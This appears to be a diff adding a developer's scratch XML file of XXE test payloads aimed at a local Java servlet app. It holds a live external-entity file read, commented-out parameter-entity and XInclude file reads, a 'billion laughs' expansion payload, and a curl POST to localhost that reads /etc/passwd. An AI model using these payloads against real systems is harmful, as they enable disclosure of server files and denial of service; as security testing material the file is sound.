@@ -1,0 +1,97 @@
+<?xml version="1.0"?>
+<!DOCTYPE data [
+  <!ENTITY xxe SYSTEM "file:/home/eshwari-nts0191/eclipse-workspace/.metadata/.plugins/org.eclipse.wst.server.core/tmp0/wtpwebapps/task/WEB-INF/students.xml">
+  
+]>
+
+<data>&xxe;</data>
+<!-- 
+ <?xml version="1.0"?>
+ <!DOCTYPE data [
+<!ENTITY % xxe SYSTEM "file:/home/eshwari-nts0191/eclipse-workspace/.metadata/.plugins/org.eclipse.wst.server.core/tmp0/wtpwebapps/task/WEB-INF/students.xml">
+  <!ENTITY a "hello">
+  %xxe;
+]> -->
+ <!--   <data>
+    <root>&xxe1;</root>
+    <ap>&a;</ap>
+    <zoho>
+        <emp>p</emp>
+        <id>1</id>
+        <emp>pr</emp>
+        <id>2</id>
+    </zoho> 
+</data>  -->
+<!--  
+<?xml version="1.0"?>
+<!DOCTYPE book [
+  <!ENTITY % ext SYSTEM "file:/home/eshwari-nts0191/eclipse-workspace/.metadata/.plugins/org.eclipse.wst.server.core/tmp0/wtpwebapps/task/WEB-INF/students.dtd">
+  %ext;
+]> -->
+
+<!--
+<book>
+  <title>&secret;</title>
+</book>
+-->
+
+<!--  <?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY a "hello">
+]>
+<foo>&a;</foo>
+
+<?xml version="1.0" encoding="UTF-8"?>
+<foo xmlns:xi="http://www.w3.org/2001/XInclude">
+  <xi:include
+      href="file:/home/eshwari-nts0191/eclipse-workspace/.metadata/.plugins/org.eclipse.wst.server.core/tmp0/wtpwebapps/task/WEB-INF/students.xml"/>
+</foo>
+-->
+
+<!-- 
+<?xml version="1.0"?>
+<!DOCTYPE lolz [
+  <!ENTITY lol "lol">
+  <!ENTITY lol1 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+  <!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+]>
+<root>&lol3;</root>
+ -->
+ 
+ <!-- 
+ curl -X POST http://localhost:8443/task/UploadTicketsServlet \
+-H "Content-Type: application/xml" \
+-d '<?xml version="1.0"?>
+<!DOCTYPE ticket [
+ <!ENTITY xxe SYSTEM "file:/etc/passwd">
+]>
+<ticket>
+  <mname>&xxe;</mname>
+  <tname>PVR</tname>
+  <time>2025-07-06T14:02</time>
+  <price>250</price>
+  <add>Test</add>
+</ticket>'
+ 
+ <?xml version="1.0"?>
+<!DOCTYPE note [
+  <!ELEMENT note (to,from,heading,body)>
+  <!ELEMENT to (#PCDATA)>
+  <!ELEMENT from (#PCDATA)>
+  <!ELEMENT heading (#PCDATA)>
+  <!ELEMENT body (#PCDATA)>
+  <!ENTITY author "John Doe">
+]>
+<note>
+  <to>Tove</to>
+  <from>&author;</from>
+  <heading>Reminder</heading>
+  <body>hi</body>
+</note>
+ 
+  -->
+
+ <!--  <!ENTITY % defs "<!ELEMENT book (title)>">
+%defs;-->
+   <!-- <!ENTITY xxe SYSTEM "file:///etc/passwd"> -->
